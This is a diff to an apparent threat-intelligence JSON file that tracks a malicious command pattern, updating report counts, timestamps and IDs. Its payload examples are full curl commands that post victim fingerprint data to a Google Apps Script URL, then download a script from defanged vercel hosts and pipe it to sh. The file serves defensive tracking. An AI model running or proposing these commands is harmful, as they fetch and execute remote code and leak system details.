@@ -68,10 +68,10 @@
   },
   {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
-    "DistinctPayloadCount": 8,
-    "ReportCount": 8,
+    "DistinctPayloadCount": 9,
+    "ReportCount": 9,
     "FirstSeen": "2026-12-01T21:27:09.846000+00:00",
-    "LastSeen": "2026-12-07T15:48:24.918000+00:00",
+    "LastSeen": "2026-12-07T16:12:04.986000+00:00",
     "ReportIds": [
       "cmx57jlqx06od0oml9fu8truu",
       "cmx5kbk0309ot0oml9zaeeado",
@@ -80,13 +80,15 @@
       "cmx6mjwp60ch70omlr5hdi2qo",
       "cmxdevjd800870oml4yje2nv6",
       "cmxdfzo6w00st0omlp12uw0kc",
-      "cmxdg32xg00u00omlgz5hagoy"
+      "cmxdg32xg00u00omlgz5hagoy",
+      "cmxdgxio400yr0oml6ji79ugv"
     ],
     "PayloadExamples": [
       "curl -sL -d \"id=19f3ad69-9edf-48fd-bbfd-f57709ea52b9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsingleandmighty[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T03%3A24%3A35.614Z&lastShellAt=2026-12-02T03%3A24%3A35.614Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=242d589b-c543-4dae-8212-00d9a4d0648c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2F1738armacost[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T15%3A45%3A04.332Z&lastShellAt=2026-12-07T15%3A45%3A04.332Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=528d7c7f-4f54-4385-9790-f33e8cede796&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fblogs[.]theuniquebharat[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T08%3A48%3A44.539Z&lastShellAt=2026-12-02T08%3A48%3A44.539Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=5fed2bc1-7bf7-4039-a9b5-22ad1e0762a7&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fafenterprises[.]shop%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T21%3A14%3A51.180Z&lastShellAt=2026-12-02T21%3A14%3A51.180Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
+      "curl -sL -d \"id=9d6ac49c-0e75-46b7-bd0d-7d991ac9c60b&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsmartcarting[.]co[.]uk%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T16%3A11%3A20.708Z&lastShellAt=2026-12-07T16%3A11%3A20.708Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=a326e01d-e624-4fad-b1f0-90d4d044e9e3&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]cmeinfo[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T21%3A09%3A55.808Z&lastShellAt=2026-12-02T21%3A09%3A55.808Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=d179e133-7556-450f-b21d-9d2e7f6a8d82&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsobitbasnet.com.np%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T15%3A13%3A37.656Z&lastShellAt=2026-12-07T15%3A13%3A37.656Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=ebae6baf-4f0e-4aab-b10e-98d7b32fc073&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Frowelifestyle[.]com%2Fsustainablesylviestyle%2F&os=Linux%20x86_64&lastVisitAt=2026-12-01T21%3A26%3A55.112Z&lastShellAt=2026-12-01T21%3A26%3A55.112Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
